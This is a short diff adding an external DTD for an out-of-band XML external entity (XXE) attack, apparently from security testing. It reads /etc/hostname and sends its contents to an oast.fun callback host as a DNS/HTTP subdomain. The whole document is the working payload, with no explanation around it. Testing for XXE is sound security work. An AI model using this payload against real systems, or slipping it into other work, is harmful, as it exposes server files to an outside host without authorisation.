@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % exfil "<!ENTITY &#x25; send SYSTEM 'http://&#x25;file;.dcq0n40prd15v252d05gu3b4oycoob1ec.oast.fun/'>">
+%exfil;
+%send;
